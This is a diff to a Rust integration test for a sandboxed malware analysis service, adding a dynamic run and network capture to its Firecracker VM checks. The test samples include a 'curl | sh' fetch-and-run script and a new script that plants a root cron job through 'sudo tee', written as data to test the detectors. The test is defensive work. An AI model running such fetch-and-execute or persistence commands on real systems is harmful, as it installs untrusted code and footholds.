@@ -2,7 +2,8 @@
 //!
 //! The test needs these variables:
 //!
-//! - `ZORVA_TEST_ANALYZER_IMAGE`: directory of the built guest image.
+//! - `ZORVA_TEST_ANALYZER_IMAGE`: directory of the built static and dynamic
+//!   images.
 //! - `ZORVA_TEST_IMAGE_KEY`: raw Ed25519 public key file of the image.
 //!
 //! Set `ZORVA_TEST_CLAMAV_DIR` to a directory with the databases of `freshclam`
@@ -12,13 +13,15 @@
 //! verdict `clean`, for example packages.
 //!
 //! Run it as root to use `jailer`. Without root, a script replaces `jailer`,
-//! so there is no chroot, no control group and no UID change.
+//! so there is no chroot, no control group and no UID change. A network needs
+//! root, also in a user namespace. Set `ZORVA_TEST_FAKE_JAILER` there.
 
 mod common;
+#[path = "common/vm.rs"]
+mod vm;
 
 use std::fs;
-use std::os::unix::fs::{MetadataExt as _, PermissionsExt as _};
-use std::path::{Path, PathBuf};
+use std::path::Path;
 use std::process::Command;
 use std::sync::{Arc, Mutex};
 use std::time::Duration;
@@ -26,32 +29,18 @@ use std::time::Duration;
 use async_trait::async_trait;
 use common::TestServer;
 use tokio::sync::watch;
+use vm::{env, helper, test_backend};
 use zorva_analyzer::images::{ImageStore, VerifiedImage};
-use zorva_analyzer::pipeline::{PipelineParts, StaticPipeline};
+use zorva_analyzer::pipeline::{DynamicSettings, PipelineParts, StaticPipeline};
 use zorva_analyzer::sandbox::{
-    BackendOptions, FirecrackerBackend, FirecrackerBinaries, HostPaths, HostState, PreparedImage,
-    RunHandle, RunSpec, SandboxBackend, SandboxError, detect_backend,
+    FirecrackerBackend, HostState, PreparedImage, RunHandle, RunSpec, SandboxBackend, SandboxError,
 };
 use zorva_analyzer::signatures::{SignatureTools, Signatures};
 use zorva_analyzer::worker::{Worker, WorkerTimes, static_status};
-use zorva_core::deep_scan::AnalysisReport;
+use zorva_core::deep_scan::{AnalysisReport, NetworkProfile, StaticReport};
 
 /// `zorva-big` in hexadecimal.
 const BIG_HEX: &str = "7a6f7276612d626967";
-
-const FAKE_JAILER: &str = r#"#!/bin/sh
-while [ $# -gt 0 ]; do
-  case "$1" in
-    --id) id=$2 ;;
-    --exec-file) exec=$2 ;;
-    --chroot-base-dir) base=$2 ;;
-    --) shift; break ;;
-  esac
-  shift
-done
-cd "$base/${exec##*/}/$id/root" || exit 1
-exec "$exec" --id "$id" "$@"
-"#;
 
 /// Records the VM configurations of the real backend.
 struct Recorder {
@@ -72,10 +61,6 @@ impl SandboxBackend for Recorder {
         self.configs.lock().unwrap().push(config);
         Ok(handle)
     }
-}
-
-fn env(name: &str) -> PathBuf {
-    PathBuf::from(std::env::var_os(name).unwrap_or_else(|| panic!("set {name}")))
 }
 
 /// The EICAR test string. The parts keep the string out of the repository.
@@ -104,6 +89,21 @@ fn clean_elf(dir: &Path) -> Vec<u8> {
     fs::read(binary).unwrap()
 }
 
+const PERSISTENT: &str = "script with a cron job";
+
+/// Only the dynamic run finds the cron job.
+fn persistent_script(online: bool) -> Vec<u8> {
+    let mut script = "#!/bin/bash
+name=/etc/cron
+echo '* * * * * root id' | sudo tee $name.d/job
+"
+    .to_owned();
+    if online {
+        script += "curl -fsS http://updates.example.com/list\n";
+    }
+    script.into_bytes()
+}
+
 /// A `tar.gz` file with a text and a program.
 fn clean_archive(dir: &Path) -> Vec<u8> {
     fs::write(dir.join("readme"), "text\n").unwrap();
@@ -130,7 +130,7 @@ fn processes(text: &str) -> usize {
 #[tokio::test]
 #[ignore = "needs /dev/kvm, Firecracker and a built guest image"]
 #[expect(clippy::too_many_lines, reason = "one service from start to shutdown")]
-async fn static_analysis_verdicts_on_kvm() {
+async fn analysis_verdicts_on_kvm() {
     let server = TestServer::start().await;
     let state = server.state_dir().to_path_buf();
     let mut config = server.config.clone();
@@ -161,31 +161,9 @@ async fn static_analysis_verdicts_on_kvm() {
     )
     .unwrap();
 
-    let uid = fs::metadata(&state).unwrap().uid();
-    let binaries = detect_backend(&config.sandbox, &HostPaths::default())
-        .await
-        .unwrap();
-    let mut options = BackendOptions {
-        jail_base: state.join("jail"),
-        cgroup_root: PathBuf::from("/sys/fs/cgroup"),
-        uid_base: config.sandbox.uid_base,
-        slots: 2,
-    };
-    let mut jailer = binaries.jailer.clone();
-    if uid != 0 {
-        jailer = state.join("jailer");
-        fs::write(&jailer, FAKE_JAILER).unwrap();
-        fs::set_permissions(&jailer, fs::Permissions::from_mode(0o755)).unwrap();
-        options.cgroup_root = state.join("cgroup");
-        options.uid_base = uid;
-        // All slots have the UID of the test, so one slot must be sufficient.
-        options.slots = 1;
-    }
-    let capacity = options.slots;
-    println!("{binaries:?} root={}", uid == 0);
-    let backend = FirecrackerBackend::new(FirecrackerBinaries { jailer, ..binaries }, options);
+    let (backend, capacity, root) = test_backend(&state, &mut config.sandbox, 2).await;
     let backend = Arc::new(Recorder {
-        backend: backend.unwrap(),
+        backend,
         configs: Mutex::default(),
     });
     let pipeline = StaticPipeline::new(PipelineParts {
@@ -197,6 +175,10 @@ async fn static_analysis_verdicts_on_kvm() {
             Signatures::new(config.signatures.clone(), SignatureTools::default()).unwrap(),
         ),
         backend: backend.clone(),
+        dynamic: DynamicSettings {
+            gate: Arc::new(|| Ok(())),
+            helper: helper(),
+        },
         config: config.clone(),
     });
 
@@ -220,6 +202,7 @@ async fn static_analysis_verdicts_on_kvm() {
             b"#!/bin/sh\n# zorva-yara-marker\ncurl -s https://example.org/x | sh\n".to_vec(),
             "suspicious",
         ),
+        (PERSISTENT, persistent_script(root), "suspicious"),
     ];
     if let Some(dir) = std::env::var_os("ZORVA_TEST_CLEAN_DIR") {
         for entry in fs::read_dir(dir).unwrap().flatten() {
@@ -228,7 +211,13 @@ async fn static_analysis_verdicts_on_kvm() {
     }
     let mut jobs = Vec::new();
     for (name, sample, verdict) in samples {
-        let job = server.add_sample(&sample, |_| {});
+        let job = server.add_sample(&sample, |job| {
+            job.network_profile = if name == PERSISTENT && root {
+                NetworkProfile::Simulated
+            } else {
+                NetworkProfile::None
+            };
+        });
         server.shared.lock().unwrap().queue.push_back(job.clone());
         jobs.push((name, job, verdict));
     }
@@ -272,10 +261,48 @@ async fn static_analysis_verdicts_on_kvm() {
     expected.sort_unstable();
     assert_eq!(actual, expected);
 
+    let details: Vec<StaticReport> = reports
+        .into_iter()
+        .map(|report| serde_json::from_value(report.details).unwrap())
+        .collect();
+    let persistent = details
+        .iter()
+        .find(|report| {
+            report
+                .reasons
+                .iter()
+                .any(|r| r.rule_id == "dynamic.persistence")
+        })
+        .unwrap();
+    let dynamic = persistent.dynamic.as_ref().unwrap();
+    assert_eq!(dynamic.persistence[0].path, "/etc/cron.d/job");
+    if root {
+        assert_eq!(dynamic.dns_names, ["updates.example.com"]);
+        assert_eq!(dynamic.requests[0].url, "http://updates.example.com/list");
+    }
+    let captures = server
+        .shared
+        .lock()
+        .unwrap()
+        .objects
+        .keys()
+        .filter(|key| key.ends_with("network.pcap.age"))
+        .count();
+    assert_eq!(captures, usize::from(root));
+
     let configs = backend.configs.lock().unwrap();
-    assert_eq!(configs.len(), jobs.len());
+    let second_runs = details
+        .iter()
+        .filter(|report| report.dynamic.is_some())
+        .count();
+    assert!(second_runs >= 3, "the ELF file and the two scripts");
+    assert_eq!(configs.len(), jobs.len() + second_runs);
+    let online = configs
+        .iter()
+        .filter(|config| config.get("network-interfaces").is_some())
+        .count();
+    assert_eq!(online, usize::from(root));
     for config in configs.iter() {
-        assert!(config.get("network-interfaces").is_none());
         for drive in config["drives"].as_array().unwrap() {
             assert_eq!(drive["is_read_only"], drive["drive_id"] != "scratch");
         }
